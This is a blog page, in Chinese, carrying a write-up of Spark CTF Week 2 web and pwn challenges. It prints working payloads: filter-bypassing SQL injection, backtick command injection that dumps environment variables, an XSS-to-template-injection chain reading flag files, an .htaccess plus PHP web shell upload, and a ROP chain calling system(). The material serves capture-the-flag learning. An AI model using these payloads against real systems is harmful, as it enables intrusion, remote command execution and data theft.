@@ -1,0 +1,370 @@
+<!DOCTYPE html><html lang="zh-CN" data-theme="light"><head><meta charset="UTF-8"><meta http-equiv="X-UA-Compatible" content="IE=edge"><meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=no"><title>Week 2 · Web / Pwn | Writeups</title><meta name="keywords" content="CTF,Writeup"><meta name="author" content="Nighting-plus"><meta name="copyright" content="Nighting-plus"><meta name="format-detection" content="telephone=no"><meta name="theme-color" content="#f7f9fe"><meta name="mobile-web-app-capable" content="yes"><meta name="apple-touch-fullscreen" content="yes"><meta name="apple-mobile-web-app-title" content="Week 2 · Web / Pwn"><meta name="application-name" content="Week 2 · Web / Pwn"><meta name="apple-mobile-web-app-capable" content="yes"><meta name="apple-mobile-web-app-status-bar-style" content="#f7f9fe"><meta property="og:type" content="article"><meta property="og:title" content="Week 2 · Web / Pwn"><meta property="og:url" content="https://nighting-plus.github.io/Writeup/spark-ctf/week2/index.html"><meta property="og:site_name" content="Writeups"><meta property="og:description" content="Web 4 题（FLAG 怪盗团·二、大爷模拟器、vibe coding 2、ez_upload）· Pwn 2 题。"><meta property="og:locale" content="zh-CN"><meta property="og:image" content="https://nighting-plus.github.io/Writeup/img/cover/week2.svg"><meta property="article:author" content="Nighting-plus"><meta property="article:tag" content="[&quot;CTF&quot;,&quot;Writeups&quot;,&quot;Web Security&quot;,&quot;Pwn&quot;]"><meta name="twitter:card" content="summary"><meta name="twitter:image" content="https://nighting-plus.github.io/Writeup/img/cover/week2.svg"><meta name="description" content="Web 4 题（FLAG 怪盗团·二、大爷模拟器、vibe coding 2、ez_upload）· Pwn 2 题。"><link rel="shortcut icon" href="/Writeup/img/favicon.svg"><link rel="canonical" href="https://nighting-plus.github.io/Writeup/spark-ctf/week2/"><link rel="preconnect" href="//cdn.cbd.int"/><meta name="google-site-verification" content="xxx"/><meta name="baidu-site-verification" content="code-xxx"/><meta name="msvalidate.01" content="xxx"/><link rel="stylesheet" href="/Writeup/css/index.css"><link rel="stylesheet" href="https://cdn.cbd.int/node-snackbar@0.1.16/dist/snackbar.min.css" media="print" onload="this.media='all'"><link rel="stylesheet" href="https://cdn.cbd.int/@fancyapps/ui@6.1.6/dist/fancybox/fancybox.css" media="print" onload="this.media='all'"><script>const GLOBAL_CONFIG = {
+  linkPageTop: undefined,
+  peoplecanvas: undefined,
+  postHeadAiDescription: {"enable":true,"gptName":"AnZhiYu","mode":"local","switchBtn":false,"btnLink":"https://afdian.net/item/886a79d4db6711eda42a52540025c377","randomNum":3,"basicWordCount":1000,"key":"xxxx","Referer":"https://xx.xx/"},
+  diytitle: {"enable":true,"leaveTitle":"w(ﾟДﾟ)w 不要走！再看看嘛！","backTitle":"♪(^∇^*)欢迎肥来！"},
+  LA51: undefined,
+  greetingBox: undefined,
+  twikooEnvId: '',
+  commentBarrageConfig:undefined,
+  music_page_default: "nav_music",
+  root: '/Writeup/',
+  preloader: {"source":2},
+  friends_vue_info: undefined,
+  navMusic: true,
+  mainTone: undefined,
+  authorStatus: {"skills":["CTF / Writeup","Web / Pwn / Reverse","GitHub: Nighting-plus"]},
+  algolia: undefined,
+  localSearch: {"path":"/Writeup/search.json","preload":true,"languages":{"hits_empty":"找不到您查询的内容：${query}"}},
+  translate: {"defaultEncoding":2,"translateDelay":0,"msgToTraditionalChinese":"繁","msgToSimplifiedChinese":"简","rightMenuMsgToTraditionalChinese":"转为繁体","rightMenuMsgToSimplifiedChinese":"转为简体"},
+  noticeOutdate: undefined,
+  highlight: {"plugin":"highlight.js","highlightCopy":true,"highlightLang":true,"highlightHeightLimit":420},
+  copy: {
+    success: '复制成功',
+    error: '复制错误',
+    noSupport: '浏览器不支持'
+  },
+  relativeDate: {
+    homepage: false,
+    simplehomepage: true,
+    post: false
+  },
+  runtime: '天',
+  date_suffix: {
+    just: '刚刚',
+    min: '分钟前',
+    hour: '小时前',
+    day: '天前',
+    month: '个月前'
+  },
+  copyright: {"copy":true,"copyrightEbable":false,"limitCount":50,"languages":{"author":"作者: Nighting-plus","link":"链接: ","source":"来源: Writeups","info":"著作权归作者所有。商业转载请联系作者获得授权，非商业转载请注明出处。","copySuccess":"复制成功，复制和转载请标注本文地址"}},
+  lightbox: 'fancybox',
+  Snackbar: {"chs_to_cht":"你已切换为繁体","cht_to_chs":"你已切换为简体","day_to_night":"你已切换为深色模式","night_to_day":"你已切换为浅色模式","bgLight":"#425AEF","bgDark":"#1f1f1f","position":"top-center"},
+  source: {
+    justifiedGallery: {
+      js: 'https://cdn.cbd.int/flickr-justified-gallery@2.2.0/dist/fjGallery.min.js',
+      css: 'https://cdn.cbd.int/flickr-justified-gallery@2.2.0/dist/fjGallery.css'
+    }
+  },
+  isPhotoFigcaption: false,
+  islazyload: true,
+  isAnchor: false,
+  shortcutKey: undefined,
+  autoDarkmode: true
+}</script><script id="config-diff">var GLOBAL_CONFIG_SITE = {
+  configTitle: 'Writeups',
+  title: 'Week 2 · Web / Pwn',
+  postAI: '',
+  pageFillDescription: 'Web, FLAG 怪盗团·二, 大爷模拟器, 小雷的 vibe coding 之旅 (2), ez_upload, Pwn, 未公开手稿, 宇宙射线·一怪盗团二分析题目这是一个问题题目直接给了代码也省得我们判断闭合方式了给的信息有过滤词可双写规避和用其他注释符显然是单引号闭合开始注入输入确认显示位获取表名获取列名获取字段值大爷模拟器题目给了文件还有立刻用查看提交历史发现关键数据分析代码首先有过滤机制是核心注入点在环境变量中进行注入访问得到回显确认可注入访问将环境变量落入文件中访问得到此处需要多次尝试小雷的之旅查看代码可以得知是全局变量过滤规则比较宽松网站还有机器人会访问网站题目提示说是模板问题直接指向了留言板那里综合所有信息能看出来是模板注入来发起攻击登录并铺垫留言板输入从而绕过过滤并实现注入获取只需要等待机器人过来查看一下留言板就可以获取到读题感觉是最简单的一道不知为何分值给这么好题目给了还限制传一眼看出要上传传上面是的内容再新建用记事本编辑输入然后上传发现需要这个简单查看一下请求头发现编码的换成编码的即可拿到未公开手稿反编译的题先吧作者很贴心地附上了一连串的字符供给我们定位那直接在命令行就可以了泄露那一堆后面取出个小端序解码就可以了得到宇宙射线一读题目加反编译显然题目意思时是想让你给文件打一个补丁然后再运行喂基址也给了版本也给了那就可以开始打了写入用来把的跳转改成无条件用的方法是读到区再调用那里写入用来构造一些的地址也要写在开头譬如运行获取',
+  isPost: true,
+  isHome: false,
+  isHighlightShrink: false,
+  isToc: true,
+  postUpdate: '2026-12-14 16:26:58',
+  postMainColor: '',
+}</script><noscript><style type="text/css">
+  #nav {
+    opacity: 1
+  }
+  .justified-gallery img {
+    opacity: 1
+  }
+
+  #recent-posts time,
+  #post-meta time {
+    display: inline !important
+  }
+</style></noscript><script>(win=>{
+      win.saveToLocal = {
+        set: (key, value, ttl) => {
+          if (ttl === 0) return
+          const now = Date.now()
+          const expiry = now + ttl * 86400000
+          const item = {
+            value,
+            expiry
+          }
+          localStorage.setItem(key, JSON.stringify(item))
+        },
+      
+        get: key => {
+          const itemStr = localStorage.getItem(key)
+      
+          if (!itemStr) {
+            return undefined
+          }
+          const item = JSON.parse(itemStr)
+          const now = Date.now()
+      
+          if (now > item.expiry) {
+            localStorage.removeItem(key)
+            return undefined
+          }
+          return item.value
+        }
+      }
+    
+      win.getScript = (url, attr = {}) => new Promise((resolve, reject) => {
+        const script = document.createElement('script')
+        script.src = url
+        script.async = true
+        script.onerror = reject
+        script.onload = script.onreadystatechange = function() {
+          const loadState = this.readyState
+          if (loadState && loadState !== 'loaded' && loadState !== 'complete') return
+          script.onload = script.onreadystatechange = null
+          resolve()
+        }
+
+        Object.keys(attr).forEach(key => {
+          script.setAttribute(key, attr[key])
+        })
+
+        document.head.appendChild(script)
+      })
+    
+      win.getCSS = (url, id = false) => new Promise((resolve, reject) => {
+        const link = document.createElement('link')
+        link.rel = 'stylesheet'
+        link.href = url
+        if (id) link.id = id
+        link.onerror = reject
+        link.onload = link.onreadystatechange = function() {
+          const loadState = this.readyState
+          if (loadState && loadState !== 'loaded' && loadState !== 'complete') return
+          link.onload = link.onreadystatechange = null
+          resolve()
+        }
+        document.head.appendChild(link)
+      })
+    
+      win.activateDarkMode = () => {
+        document.documentElement.setAttribute('data-theme', 'dark')
+        if (document.querySelector('meta[name="theme-color"]') !== null) {
+          document.querySelector('meta[name="theme-color"]').setAttribute('content', '#18171d')
+        }
+      }
+      win.activateLightMode = () => {
+        document.documentElement.setAttribute('data-theme', 'light')
+        if (document.querySelector('meta[name="theme-color"]') !== null) {
+          document.querySelector('meta[name="theme-color"]').setAttribute('content', '#f7f9fe')
+        }
+      }
+      const t = saveToLocal.get('theme')
+    
+          const isDarkMode = window.matchMedia('(prefers-color-scheme: dark)').matches
+          const isLightMode = window.matchMedia('(prefers-color-scheme: light)').matches
+          const isNotSpecified = window.matchMedia('(prefers-color-scheme: no-preference)').matches
+          const hasNoSupport = !isDarkMode && !isLightMode && !isNotSpecified
+
+          if (t === undefined) {
+            if (isLightMode) activateLightMode()
+            else if (isDarkMode) activateDarkMode()
+            else if (isNotSpecified || hasNoSupport) {
+              const now = new Date()
+              const hour = now.getHours()
+              const isNight = hour <= 6 || hour >= 18
+              isNight ? activateDarkMode() : activateLightMode()
+            }
+            window.matchMedia('(prefers-color-scheme: dark)').addListener(e => {
+              if (saveToLocal.get('theme') === undefined) {
+                e.matches ? activateDarkMode() : activateLightMode()
+              }
+            })
+          } else if (t === 'light') activateLightMode()
+          else activateDarkMode()
+        
+      const asideStatus = saveToLocal.get('aside-status')
+      if (asideStatus !== undefined) {
+        if (asideStatus === 'hide') {
+          document.documentElement.classList.add('hide-aside')
+        } else {
+          document.documentElement.classList.remove('hide-aside')
+        }
+      }
+    
+      const detectApple = () => {
+        if(/iPad|iPhone|iPod|Macintosh/.test(navigator.userAgent)){
+          document.documentElement.classList.add('apple')
+        }
+      }
+      detectApple()
+    })(window)</script><link rel="stylesheet" href="/Writeup/css/anzhiyu-final.css"><meta name="generator" content="Hexo 8.1.2"></head><body data-type="anzhiyu"><div id="web_bg"></div><div id="an_music_bg"></div><link rel="stylesheet" href="https://cdn.cbd.int/anzhiyu-theme-static@1.1.10/progress_bar/progress_bar.css"/><script async="async" src="https://cdn.cbd.int/pace-js@1.2.4/pace.min.js" data-pace-options="{ &quot;restartOnRequestAfter&quot;:false,&quot;eventLag&quot;:false}"></script><div class="post" id="body-wrap"><header class="post-bg" id="page-header"><nav id="nav"><div id="nav-group"><span id="blog_name"><a id="site-name" href="/Writeup/" accesskey="h"><div class="title">Writeups</div><i class="anzhiyufont anzhiyu-icon-house-chimney"></i></a></span><div class="mask-name-container"><div id="name-container"><a id="page-name" href="javascript:anzhiyu.scrollToDest(0, 500)">PAGE_NAME</a></div></div><div id="menus"><div class="menus_items"><div class="menus_item"><a class="site-page faa-parent animated-hover" href="/Writeup/"><span> 首页</span></a></div><div class="menus_item"><a class="site-page faa-parent animated-hover" href="/Writeup/archives/"><span> 隧道</span></a></div><div class="menus_item"><a class="site-page faa-parent animated-hover" href="/Writeup/categories/"><span> 分类</span></a></div><div class="menus_item"><a class="site-page faa-parent animated-hover" href="/Writeup/tags/"><span> 标签</span></a></div><div class="menus_item"><a class="site-page faa-parent animated-hover" href="/Writeup/spark-ctf/"><span> Spark CTF</span></a></div></div></div><div id="nav-right"><div class="nav-button" id="randomPost_button"><a class="site-page" onclick="toRandomPost()" title="随机前往一个文章" href="javascript:void(0);"><i class="anzhiyufont anzhiyu-icon-dice"></i></a></div><div class="nav-button" id="search-button"><a class="site-page social-icon search" href="javascript:void(0);" title="搜索🔍" accesskey="s"><i class="anzhiyufont anzhiyu-icon-magnifying-glass"></i><span> 搜索</span></a></div><input id="center-console" type="checkbox"/><label class="widget" for="center-console" title="中控台" onclick="anzhiyu.switchConsole();"><i class="left"></i><i class="widget center"></i><i class="widget right"></i></label><div id="console"><div class="console-card-group-reward"><ul class="reward-all console-card"><li class="reward-item"><a href="https://npm.elemecdn.com/anzhiyu-blog@1.1.6/img/post/common/qrcode-weichat.png" target="_blank"><img class="post-qr-code-img" alt="微信" src="https://npm.elemecdn.com/anzhiyu-blog@1.1.6/img/post/common/qrcode-weichat.png"/></a><div class="post-qr-code-desc">微信</div></li><li class="reward-item"><a href="https://npm.elemecdn.com/anzhiyu-blog@1.1.6/img/post/common/qrcode-alipay.png" target="_blank"><img class="post-qr-code-img" alt="支付宝" src="https://npm.elemecdn.com/anzhiyu-blog@1.1.6/img/post/common/qrcode-alipay.png"/></a><div class="post-qr-code-desc">支付宝</div></li></ul></div><div class="console-card-group"><div class="console-card-group-left"><div class="console-card" id="card-newest-comments"><div class="card-content"><div class="author-content-item-tips">互动</div><span class="author-content-item-title"> 最新评论</span></div><div class="aside-list"><span>正在加载中...</span></div></div></div><div class="console-card-group-right"><div class="console-card tags"><div class="card-content"><div class="author-content-item-tips">兴趣点</div><span class="author-content-item-title">寻找你感兴趣的领域</span><div class="card-tags"><div class="item-headline"></div><div class="card-tag-cloud"><a href="/Writeup/tags/CTF/" style="font-size: 1.05rem;">CTF<sup>4</sup></a><a href="/Writeup/tags/Writeup/" style="font-size: 1.05rem;">Writeup<sup>4</sup></a></div></div><hr/></div></div><div class="console-card history"><div class="item-headline"><i class="anzhiyufont anzhiyu-icon-box-archiv"></i><span>文章</span></div><div class="card-archives"><div class="item-headline"><i class="anzhiyufont anzhiyu-icon-archive"></i><span>归档</span></div><ul class="card-archive-list"><li class="card-archive-list-item"><a class="card-archive-list-link" href="/Writeup/archives/2026/11/"><span class="card-archive-list-date">十一月 2026</span><div class="card-archive-list-count-group"><span class="card-archive-list-count">1</span><span>篇</span></div></a></li><li class="card-archive-list-item"><a class="card-archive-list-link" href="/Writeup/archives/2026/10/"><span class="card-archive-list-date">十月 2026</span><div class="card-archive-list-count-group"><span class="card-archive-list-count">3</span><span>篇</span></div></a></li></ul></div><hr/></div></div></div><div class="button-group"><div class="console-btn-item"><a class="darkmode_switchbutton" title="显示模式切换" href="javascript:void(0);"><i class="anzhiyufont anzhiyu-icon-moon"></i></a></div><div class="console-btn-item" id="consoleHideAside" onclick="anzhiyu.hideAsideBtn()" title="边栏显示控制"><a class="asideSwitch"><i class="anzhiyufont anzhiyu-icon-arrows-left-right"></i></a></div><div class="console-btn-item" id="consoleMusic" onclick="anzhiyu.musicToggle()" title="音乐开关"><a class="music-switch"><i class="anzhiyufont anzhiyu-icon-music"></i></a></div></div><div class="console-mask" onclick="anzhiyu.hideConsole()" href="javascript:void(0);"></div></div><div class="nav-button" id="nav-totop"><a class="totopbtn" href="javascript:void(0);"><i class="anzhiyufont anzhiyu-icon-arrow-up"></i><span id="percent" onclick="anzhiyu.scrollToDest(0,500)">0</span></a></div><div id="toggle-menu"><a class="site-page" href="javascript:void(0);" title="切换"><i class="anzhiyufont anzhiyu-icon-bars"></i></a></div></div></div></nav><div id="post-info"><div id="post-firstinfo"><div class="meta-firstline"><a class="post-meta-original">原创</a><span class="post-meta-categories"><span class="post-meta-separator"></span><i class="anzhiyufont anzhiyu-icon-inbox post-meta-icon"></i><a class="post-meta-categories" href="/Writeup/categories/Spark-CTF/" itemprop="url">Spark CTF</a></span><span class="article-meta tags"><a class="article-meta__tags" href="/Writeup/tags/CTF/" tabindex="-1" itemprop="url"> <span> <i class="anzhiyufont anzhiyu-icon-hashtag"></i>CTF</span></a><a class="article-meta__tags" href="/Writeup/tags/Writeup/" tabindex="-1" itemprop="url"> <span> <i class="anzhiyufont anzhiyu-icon-hashtag"></i>Writeup</span></a></span></div></div><h1 class="post-title" itemprop="name headline">Week 2 · Web / Pwn</h1><div id="post-meta"><div class="meta-firstline"><span class="post-meta-date"><i class="anzhiyufont anzhiyu-icon-calendar-days post-meta-icon"></i><span class="post-meta-label">发表于</span><time class="post-meta-date-created" itemprop="dateCreated datePublished" datetime="2026-10-10T12:37:17.000Z" title="发表于 2026-10-10 20:37:17">2026-10-10</time><span class="post-meta-separator"></span><i class="anzhiyufont anzhiyu-icon-history post-meta-icon"></i><span class="post-meta-label">更新于</span><time class="post-meta-date-updated" itemprop="dateCreated datePublished" datetime="2026-12-14T08:26:58.087Z" title="更新于 2026-12-14 16:26:58">2026-12-14</time></span></div><div class="meta-secondline"><span class="post-meta-separator"></span><span class="post-meta-wordcount"><i class="anzhiyufont anzhiyu-icon-file-word post-meta-icon" title="文章字数"></i><span class="post-meta-label" title="文章字数">字数总计:</span><span class="word-count" title="文章字数">0</span><span class="post-meta-separator"></span><i class="anzhiyufont anzhiyu-icon-clock post-meta-icon" title="阅读时长"></i><span class="post-meta-label" title="阅读时长">阅读时长:</span><span>1分钟</span></span></div></div></div><section class="main-hero-waves-area waves-area"><svg class="waves-svg" xmlns="http://www.w3.org/2000/svg" xlink="http://www.w3.org/1999/xlink" viewBox="0 24 150 28" preserveAspectRatio="none" shape-rendering="auto"><defs><path id="gentle-wave" d="M -160 44 c 30 0 58 -18 88 -18 s 58 18 88 18 s 58 -18 88 -18 s 58 18 88 18 v 44 h -352 Z"></path></defs><g class="parallax"><use href="#gentle-wave" x="48" y="0"></use><use href="#gentle-wave" x="48" y="3"></use><use href="#gentle-wave" x="48" y="5"></use><use href="#gentle-wave" x="48" y="7"></use></g></svg></section><div id="post-top-cover"><img class="nolazyload" id="post-top-bg" src="/Writeup/img/cover/week2.svg"></div></header><main id="blog-container"><div class="layout" id="content-inner"><div id="post"><article class="post-content" id="article-container" itemscope itemtype="https://nighting-plus.github.io/Writeup/spark-ctf/week2/"><header><a class="post-meta-categories" href="/Writeup/categories/Spark-CTF/" itemprop="url">Spark CTF</a><a href="/Writeup/tags/CTF/" tabindex="-1" itemprop="url">CTF</a><a href="/Writeup/tags/Writeup/" tabindex="-1" itemprop="url">Writeup</a><h1 id="CrawlerTitle" itemprop="name headline">Week 2 · Web / Pwn</h1><span itemprop="author" itemscope itemtype="http://schema.org/Person">Nighting-plus</span><time itemprop="dateCreated datePublished" datetime="2026-10-10T12:37:17.000Z" title="发表于 2026-10-10 20:37:17">2026-10-10</time><time itemprop="dateCreated datePublished" datetime="2026-12-14T08:26:58.087Z" title="更新于 2026-12-14 16:26:58">2026-12-14</time></header><h2 id="Web"><a href="#Web" class="headerlink" title="Web"></a>Web</h2><h3 id="FLAG-怪盗团·二"><a href="#FLAG-怪盗团·二" class="headerlink" title="FLAG 怪盗团·二"></a>FLAG 怪盗团·二</h3><ol>
+<li>分析题目<br>这是一个sqli问题。题目直接给了php代码，也省得我们判断闭合方式了<br><img src= "data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" onerror="this.onerror=null,this.src=&quot;/img/404.jpg&quot;" data-lazy-src="/Writeup/spark-ctf/images/2026-10-10-20-42-48.png"><br>给的信息有过滤词，可双写规避和用其他注释符。显然是单引号闭合</li>
+<li>开始注入<br>输入<br><strong>‘ununionion seselectlect 1,2,3,4#</strong><br>确认显示位<br><img src= "data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" onerror="this.onerror=null,this.src=&quot;/img/404.jpg&quot;" data-lazy-src="/Writeup/spark-ctf/images/2026-10-10-20-47-23.png"><br><strong>‘ununionion seselectlect 1,group_concat(table_name),3,4 frfromom infoorrmation_schema.tables where table_schema&#x3D;database()#</strong><br>获取表名<br><img src= "data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" onerror="this.onerror=null,this.src=&quot;/img/404.jpg&quot;" data-lazy-src="/Writeup/spark-ctf/images/2026-10-10-20-50-58.png"><br>获取列名<br><strong>‘ununionion seselectlect 1,group_concat(column_name),3,4 frfromom infoorrmation_schema.columns where table_name&#x3D;’flag’#</strong><br><img src= "data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" onerror="this.onerror=null,this.src=&quot;/img/404.jpg&quot;" data-lazy-src="/Writeup/spark-ctf/images/2026-10-10-20-54-14.png"><br>获取字段值<br><strong>‘ununionion seselectlect 1,flag,3,4 frfromom flag#</strong><br><img src= "data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" onerror="this.onerror=null,this.src=&quot;/img/404.jpg&quot;" data-lazy-src="/Writeup/spark-ctf/images/2026-10-10-20-56-44.png"></li>
+</ol>
+<h3 id="大爷模拟器"><a href="#大爷模拟器" class="headerlink" title="大爷模拟器"></a>大爷模拟器</h3><ol>
+<li>git<br>题目给了文件，还有.git，立刻用git查看提交历史，发现关键数据<br><img src= "data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" onerror="this.onerror=null,this.src=&quot;/img/404.jpg&quot;" data-lazy-src="/Writeup/spark-ctf/images/2026-10-10-21-04-30.png"></li>
+<li>分析代码<br>首先，waf.php有过滤机制，test.php是核心注入点，flag在环境变量中，open_basedir&#x3D;&#x2F;var&#x2F;www&#x2F;html:&#x2F;tmp\</li>
+<li>进行注入<br>访问<strong><a target="_blank" rel="noopener" href="http://0.0.0.0//index.php?page=test&ip=0.0.0.0">http://0.0.0.0//index.php?page=test&amp;ip=0.0.0.0</a></strong><br>得到回显，确认可注入<br>访问<a target="_blank" rel="noopener" href="http://0.0.0.0/index.php?page=test&ip=0.0.0.0%60ps%20eww%20-C%20device-agent%20%3E%20/tmp/out.txt%60%EF%BC%8C%E5%B0%86%E7%8E%AF%E5%A2%83%E5%8F%98%E9%87%8F%E8%90%BD%E5%85%A5%E6%96%87%E4%BB%B6%E4%B8%AD">http://0.0.0.0/index.php?page=test&amp;ip=0.0.0.0%60ps%20eww%20-C%20device-agent%20%3E%20/tmp/out.txt%60，将环境变量落入文件中</a><br>访问<a target="_blank" rel="noopener" href="http://0.0.0.0/index.php?page=test&ip=0.0.0.0%60dd%20if=/tmp/out.txt%20bs=1%20skip=1200%20count=120%60%E5%BE%97%E5%88%B0flag%EF%BC%88%E6%AD%A4%E5%A4%84%E9%9C%80%E8%A6%81%E5%A4%9A%E6%AC%A1%E5%B0%9D%E8%AF%95%EF%BC%89">http://0.0.0.0/index.php?page=test&amp;ip=0.0.0.0`dd%20if=/tmp/out.txt%20bs=1%20skip=1200%20count=120`得到flag（此处需要多次尝试）</a><br><img src= "data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" onerror="this.onerror=null,this.src=&quot;/img/404.jpg&quot;" data-lazy-src="/Writeup/spark-ctf/images/2026-10-11-09-23-56.png"></li>
+</ol>
+<h3 id="小雷的-vibe-coding-之旅-2"><a href="#小雷的-vibe-coding-之旅-2" class="headerlink" title="小雷的 vibe coding 之旅 (2)"></a>小雷的 vibe coding 之旅 (2)</h3><ol>
+<li><p>查看代码<br>可以得知，announcement是全局变量，过滤规则比较宽松，网站还有机器人admin会访问网站，题目提示说是模板问题，直接指向了留言板那里。综合所有信息，能看出来是模板注入来发起XSS攻击</p>
+</li>
+<li><p>登录并铺垫<br>留言板输入</p>
+<figure class="highlight plaintext"><table><tr><td class="code"><pre><code class="hljs plaintext">&lt;img src=x OnError=&quot;fetch(&#x27;/admin&#x27;,&#123;method:&#x27;POST&#x27;,headers:&#123;&#x27;Content-Type&#x27;:&#x27;application/x-www-form-urlencoded&#x27;&#125;,body:&#x27;announcement=&#x27;+encodeURIComponent(&#x27;&#123;&#123; cycler.__init__.__globals__.os.popen(&amp;quot;ls /; cat /flag_*&amp;quot;).read() &#125;&#125;&#x27;)&#125;)&quot;&gt;<br></code></pre></td></tr></table></figure>
+<p>从而绕过过滤，并实现注入</p>
+</li>
+<li><p>获取flag<br>只需要等待admin机器人过来查看一下留言板，就可以获取到<br><img src= "data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" onerror="this.onerror=null,this.src=&quot;/img/404.jpg&quot;" data-lazy-src="/Writeup/spark-ctf/images/2026-10-11-12-27-35.png"></p>
+</li>
+</ol>
+<h3 id="ez-upload"><a href="#ez-upload" class="headerlink" title="ez_upload"></a>ez_upload</h3><ol>
+<li><p>读题<br>感觉是最简单的一道，不知为何分值给这么好。题目给了apache，还限制传jpg，一眼看出要上传.htaccess</p>
+</li>
+<li><p>传.htaccess</p>
+<figure class="highlight bash"><table><tr><td class="code"><pre><code class="hljs bash">AddType application/x-httpd-php .jpg<br></code></pre></td></tr></table></figure>
+<p>上面是.htaccess的内容<br>再新建jpg，用记事本编辑，输入</p>
+<figure class="highlight php"><table><tr><td class="code"><pre><code class="hljs php">GIF89a&lt;script language=<span class="hljs-string">&quot;php&quot;</span>&gt;<span class="hljs-title function_ invoke__">system</span>(<span class="hljs-variable">$_GET</span>[<span class="hljs-string">&quot;c&quot;</span>]);&lt;/script&gt;<br></code></pre></td></tr></table></figure>
+<p>然后上传发现需要admin。这个简单，查看一下请求头发现base64编码的guest，换成base64编码的admin即可</p>
+</li>
+<li><p>拿到flag<br><img src= "data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" onerror="this.onerror=null,this.src=&quot;/img/404.jpg&quot;" data-lazy-src="/Writeup/spark-ctf/images/2026-10-11-12-46-45.png"></p>
+</li>
+</ol>
+<h2 id="Pwn"><a href="#Pwn" class="headerlink" title="Pwn"></a>Pwn</h2><h3 id="未公开手稿"><a href="#未公开手稿" class="headerlink" title="未公开手稿"></a>未公开手稿</h3><ol>
+<li>反编译<br>fmt leak的题，先IDA吧<br><img src= "data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" onerror="this.onerror=null,this.src=&quot;/img/404.jpg&quot;" data-lazy-src="/Writeup/spark-ctf/images/2026-10-12-16-30-34.png"><br>作者很贴心地附上了一连串的字符供给我们定位，那直接在命令行nc就可以了</li>
+<li>泄露flag<br><img src= "data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" onerror="this.onerror=null,this.src=&quot;/img/404.jpg&quot;" data-lazy-src="/Writeup/spark-ctf/images/2026-10-12-16-38-26.png"><br>那一堆c后面取出8个，小端序解码就可以了。得到<br><strong>flag{REDACTED}</strong></li>
+</ol>
+<h3 id="宇宙射线·一"><a href="#宇宙射线·一" class="headerlink" title="宇宙射线·一"></a>宇宙射线·一</h3><ol>
+<li><p>读题目加反编译<br>显然题目意思时是想让你给pwn文件打一个补丁，然后再运行喂payload。基址也给了，版本也给了，那就可以开始打了<br>round写入(0x120f, 0xeb, ‘canary’)，用来把canary的跳转改成无条件，用的方法是gets读到bss区再调用system()<br>build那里写入</p>
+<figure class="highlight python"><table><tr><td class="code"><pre><code class="hljs Python">libc = ELF(os.path.join(HERE, <span class="hljs-string">&#x27;libc.so.6&#x27;</span>))<br>bss = libc_base + libc.bss()          <br>payload = flat(<br>    <span class="hljs-string">b&#x27;A&#x27;</span> * <span class="hljs-number">0x58</span>,                     <br>    <span class="hljs-string">b&#x27;B&#x27;</span> * <span class="hljs-number">8</span>,                        <br>    <span class="hljs-string">b&#x27;C&#x27;</span> * <span class="hljs-number">8</span>,                         <br>    libc_base + POP_RDI, bss,<br>    libc_base + GETS,<br>    libc_base + POP_RDI, bss,<br>    libc_base + SYSTEM,<br>)<br><span class="hljs-keyword">assert</span> <span class="hljs-built_in">len</span>(payload) &lt;= <span class="hljs-number">240</span>, <span class="hljs-string">f&#x27;payload too long: <span class="hljs-subst">&#123;<span class="hljs-built_in">len</span>(payload)&#125;</span>&#x27;</span><br>payload = payload.ljust(<span class="hljs-number">240</span>, <span class="hljs-string">b&#x27;X&#x27;</span>) + <span class="hljs-string">b&#x27;cat flag\x00&#x27;</span><br><span class="hljs-keyword">return</span> payload<br></code></pre></td></tr></table></figure>
+<p>用来构造payload，一些gadget的地址也要写在开头譬如<br>POP_RDI &#x3D; 0x10c08d   # pop rdi; ret<br>GETS    &#x3D; 0x87160    # gets()<br>SYSTEM  &#x3D; 0x58750    # system()</p>
+</li>
+<li><p>运行获取flag<br><img src= "data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" onerror="this.onerror=null,this.src=&quot;/img/404.jpg&quot;" data-lazy-src="/Writeup/spark-ctf/images/2026-10-15-11-26-07.png"></p>
+</li>
+</ol>
+</article><nav class="pagination-post" id="pagination"><div class="prev-post pull-left"><a href="/Writeup/spark-ctf/week1/"><img class="prev-cover" src= "data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" onerror="this.onerror=null,this.src=&quot;/img/404.jpg&quot;" data-lazy-src="/Writeup/img/cover/week1.svg" onerror="onerror=null;src='/Writeup/img/404.jpg'" alt="cover of previous post"><div class="pagination-info"><div class="label">上一篇</div><div class="prev_info">Week 1 · Web / Pwn / Reverse / Misc / Crypto</div></div></a></div><div class="next-post pull-right"><a href="/Writeup/spark-ctf/week3/"><img class="next-cover" src= "data:image/gif;base64,R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7" onerror="this.onerror=null,this.src=&quot;/img/404.jpg&quot;" data-lazy-src="/Writeup/img/cover/week3.svg" onerror="onerror=null;src='/Writeup/img/404.jpg'" alt="cover of next post"><div class="pagination-info"><div class="label">下一篇</div><div class="next_info">Week 3 · Web / Pwn</div></div></a></div></nav><div class="relatedPosts"><div class="headline"><i class="anzhiyufont anzhiyu-icon-thumbs-up fa-fw" style="font-size: 1.5rem; margin-right: 